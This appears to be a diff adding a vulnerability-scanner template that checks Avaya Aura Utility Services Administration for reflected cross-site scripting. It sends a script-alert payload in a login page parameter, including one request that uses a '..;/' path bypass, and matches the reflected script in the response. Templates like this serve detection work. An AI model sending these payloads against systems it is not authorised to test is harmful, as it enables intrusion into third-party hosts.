@@ -1,0 +1,31 @@
+id: avaya-aura-xss
+info:
+  name: Avaya Aura Utility Services Administration - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - avaya
+  - aura
+  - iot
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin/public/login.jsp?error=%3Cscript%3Ealert(document.domain)%3C/script%3e'
+  - '{{BaseURL}}/acs/..;/admin/public/login.jsp?error=%3Cscript%3Ealert(document.domain)%3C/script%3e'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - Avaya Aura Device Services
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
